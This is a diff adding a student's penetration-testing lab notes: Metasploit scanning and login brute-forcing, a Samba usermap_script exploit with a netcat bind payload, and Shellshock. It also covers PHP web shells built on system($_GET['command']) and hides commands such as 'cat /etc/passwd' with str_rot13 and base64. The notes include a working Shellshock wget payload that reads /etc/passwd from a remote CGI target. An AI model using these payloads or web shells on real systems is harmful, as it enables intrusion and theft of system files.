@@ -30,3 +30,36 @@ These labs are where I use Metasploit for scanning and attacking my target VMs. 
 My first task in Lab 5-1 was creating a workspace for the labs this week. I did this with the command workspace -a 335-Week5. This creates and places me in the workspace named 335-Week5. Then, I needed to establish a host in the workspace (basically my target). I did this by running the db_nmap command, which works the exact same way the nmap command does. I ran the command against my target VM, which got placed in my hosts (run the hosts command to see the list of targets you have). Before I could do any password guessing on the target, I needed to find the specific module in Metasploit to do so. This was done with the search command. Since I knew my terms (scanner, mysql), I was able to search and find a module that allowed me to scan and test passwords (logins) on the target. The use command was used to enter the module, though I did need to write out the path to the module (thankfully, Metasploit has "tab complete" so it was faster than typing the whole thing out). Once in the module, I used the info command to see the options that are in the module and which were required for the module to work. Then, I used the set [option] [option-setting] command to configure the different options in the module (example: set RHOST 192.168.121.137). After I was done configuring the options, I simply used the exploit command. This runs the module on the target. It's also possible to just use the run command since they are the same thing. Later on I went back and used an ssh scanner in order to log in as an admin user on my target VM via an ssh session. The process was the same, but there was a new feature. Scanning ssh and testing logins also starts/opens an ssh session on a successful login. To take advantage of this, I ran the sessions command to see the session that was active. After some time, I finally figured out how the session command works to run commands on the target in the session. Using sessions -c [command] ran the command on the target. As a side note, if you have more than one session going, add an -i at the end and specify the session, otherwise it will run the command on all active sessions.
 
 Lab 5-2 was much the same, but this time with SAMBA instead of either mysql or ssh. However, my earlier db_nmap was a generically ran nmap that did nothing special but check for ports. Lets fix that and learn more about the ports. Run the db_nmap command again with -sV active (I also suggest the -T5 to speed the process up). This should add info on just about every single open port. To check the ports, use the services command. It'll show you all the open ports of the different hosts, including the protocol, the name of the service running on that port, and with the -sV scan, the information about that service running on those ports. From this I learned that SAMBA is running on tcp ports 139 and 445. Next I needed to use a module that could scan for the SMB version being used on the ports. I could specify to shorten the search in the search command by using keywords and values. An example of what I mean is search type:auxiliary. This limits the search to auxiliary, though to find other specifiers that could shorten your search further, use the search -h command to see the different keywords you can use. Once I had the module and started using it, I simply specified my target (RHOST) and ran the exploit. It told me the exact version of SAMBA was being used and on which port (445/tcp). I then looked up this version of SAMBA for weaknesses that are known. It took a little time, but I eventually found an exploit to run (it doesn't really matter which one, so pick an exploit that works). I went with a usermap_scrip exploit. The reason it doesn't exactly matter is because I'm customizing the payload of the "attack" to allow me to run command to the target using netcat. To set the payload, I used the set payload command and specified the kind of payload (cmd/unix/bind_netcat). The show payloads command can show you the list of payloads you can use. After I ran the exploit and tested it to make sure it works, I opened up Wireshark on my Kali VM. This was so I can run the exploit again and try to capture where the exploit takes place. From what I found, the exploit that I chose affects the Session Setup AndX Reuest part of SMB protocol. Once I was done with figuring out where the exploit was working in the data packets sent from computer to computer, I was effectively done with the lab.
+
+### Lab 6-1
+Date: 4/1/21
+
+* To run arbitrary code, use the following code:
+
+      var_function='() { echo 'shellshock-example';}; echo shocked' bash -c "echo VULNERABLE"
+* The above command creates a variable that, when a new shell is opened after the variable is exported, runs an arbitrary command imbedded in the variable. This is basically how most shellshocks work, by making a variable that secretly have a command hidden inside.
+* To carry out shellshock from a remote box, can use the wget command to send GET requests to customize the USER-AGENT string of a GET request. The general format is as follows:
+      wget -U "() {test;};echo \"Content-type:text/plain\"; echo; echo;/bin/cat /etc/passwd http://x.x.x.x/cgi-bin/file
+* Note that the x's are the IP of the target box and the cgi-bin/file is a stand in for the file you wish to take with a future curl command.
+
+### Lab 9-1
+Date: 4/1/21
+
+* php files are written as:
+
+      <?php [commands/functions] ?>
+* $_GET['string'] allows a user to insert values in the URL of website to change a page
+* system($_GET['command']) will run whatever command is fed as the GET request (command=pwd, for example)
+* Spaces in URLs are represented as either %+ or %20 (I had more luck with %20 than %+)
+* To set a variable in a php file that is fed by GET, it should look like this:
+
+      $var=$_GET['command'];
+* exec() runs a command or set of commands, but unlike system which can display the results, exec only runs the command and doesn't display the results. Can use if-else statements and echo to show an outcome.
+* If using multiple GETs, put them on different lines.
+* For a minimal "letters" php script, use $_ as a variable for the first GET and then use $_($_GET['command']) to execute (assuming the first GET is a function like system).
+* Can download files with this method from off the internet and install them into an output file (using curl -o as the command)
+* Obfuscating is basically hiding the direct commands by using a method of altering the text. Three techniques are base64_encode(), gzdeflate(), and str_rot13().
+* If using obfuscating methods, must calculate the value before hand and have the decoder in the php script. Example:
+
+      str_rot13("cat /etc/passwd") = png /rgp/cnffjq | str_rot13("png /rgp/cnffjq) = cat /etc/passwd
+* Do note that there are online sources that can help with calculating these values.
